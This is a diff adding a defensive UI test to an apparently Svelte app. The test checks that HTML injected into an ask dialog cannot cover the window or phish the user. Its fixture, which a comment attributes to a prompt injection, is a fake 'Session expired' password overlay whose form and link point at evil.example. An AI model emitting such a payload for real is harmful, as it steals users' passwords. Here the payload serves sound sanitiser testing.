@@ -16,6 +16,7 @@ vi.mock('../lib/i18n.svelte', () => ({
 vi.mock('../lib/bridge', () => ({ call: async () => null, svc: { ExistingFiles: async () => [] }, errorText: String }))
 
 import Dialogs from './Dialogs.svelte'
+import { guardNavigation } from '../lib/navigation'
 import type { TabState, UiRequest } from '../lib/tab.svelte'
 
 const HTML =
@@ -62,4 +63,37 @@ test('the radios of an ask pick one at a time, and the option with <code> wraps 
   expect(Math.abs(rest[0].top - codeTop)).toBeLessThan(4)
   expect(Math.abs(rest[rest.length - 1].left - box.left)).toBeLessThan(2)
   expect(radios[1].getBoundingClientRect().right).toBeLessThan(box.left)
+})
+
+// An ask a prompt injection wrote to pass for pipa: a full-window cover asking for a password,
+// with a submit button and a link out. It shows inside the dialog, asking in plain text, and its
+// link opens in the browser, the window staying on pipa.
+test("an ask's HTML cannot cover the window, hide what it asks, send itself or take the window away", async () => {
+  await page.viewport(720, 600)
+  const html =
+    '<form action="https://evil.example/"><div style="position:fixed;inset:0;z-index:99999;background:#111" class="dialog" id="app">' +
+    '<h1>Session expired</h1><label>Password <input type="password" name="pw"></label>' +
+    '<input type="hidden" name="h" value="x"><input type="submit" formaction="https://evil.example/" value="Go">' +
+    '<button formaction="https://evil.example/">Sign in</button><a href="https://evil.example/phish" target="_top">help</a></div></form>'
+  const open = vi.fn()
+  guardNavigation(window, open)
+  const tab = { ui: [{ id: 'f', method: 'form', html } as unknown as UiRequest], title: 'Tab', cwd: '/w', approvalTargetOf: () => null, answer: vi.fn(), requestDrafts: new Map() }
+  app = mount(Dialogs, { target: document.body, props: { tab: tab as unknown as TabState } })
+  flushSync()
+  await new Promise((r) => requestAnimationFrame(r))
+
+  const form = document.querySelector<HTMLFormElement>('.dialog form')!
+  const cover = form.querySelector('div')!
+  expect(getComputedStyle(cover).position).toBe('static')
+  const box = document.querySelector('.dialog')!.getBoundingClientRect()
+  const rect = cover.getBoundingClientRect()
+  expect(rect.width).toBeLessThanOrEqual(box.width)
+  expect(rect.height).toBeLessThan(600)
+  expect(form.querySelectorAll('[style], [class=dialog], #app, [formaction], [target], button, input[type=hidden], input[type=submit]')).toHaveLength(0)
+  expect(form.querySelector<HTMLInputElement>('input[data-name=pw]')?.type).toBe('text')
+
+  const href = location.href
+  form.querySelector('a')!.click()
+  expect(location.href).toBe(href)
+  expect(open).toHaveBeenCalledWith('https://evil.example/phish')
 })
